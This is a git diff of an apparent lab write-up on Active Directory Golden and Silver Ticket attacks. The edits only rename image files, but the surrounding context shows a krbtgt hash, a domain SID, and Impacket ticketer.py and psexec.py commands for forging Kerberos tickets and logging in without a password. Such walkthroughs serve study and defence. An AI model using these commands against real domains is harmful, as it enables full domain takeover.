@@ -42,7 +42,7 @@ Here we retrieve the hash of the `krbtgt` account.
 
 * 2ebd06648a79ae82327c33648b68aa82
 
-<figure><img src="../../.gitbook/assets/image (14) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (14) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 We also recover the `Domain SID`.
 
@@ -54,7 +54,7 @@ Get-ADDomain
 
 * S-1-5-21-3587670147-487768648-1292400310
 
-<figure><img src="../../.gitbook/assets/image (15) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (15) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 With `ticketer.py` we can generate a Golden Ticket for this account.
 
@@ -72,7 +72,7 @@ export KRB5CCNAME=/home/jordan/administrador.ccache
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (17).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (17) (1).png" alt=""><figcaption></figcaption></figure>
 
 Once the ticket is loaded, we can log in remotely without a password.
 
@@ -82,7 +82,7 @@ psexec.py whoami.local/administrador@DC01.whoami.local -k -no-pass
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (18).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (18) (1).png" alt=""><figcaption></figcaption></figure>
 
 To generate a Silver Ticket, the principle remains the same, but the ticket is for a specific service.
 
@@ -92,4 +92,4 @@ ticketer.py -nthash 2ebd06648a79ae82327c33648b68aa82 -domain-sid S-1-5-21-358767
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (20).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (20) (1).png" alt=""><figcaption></figcaption></figure>
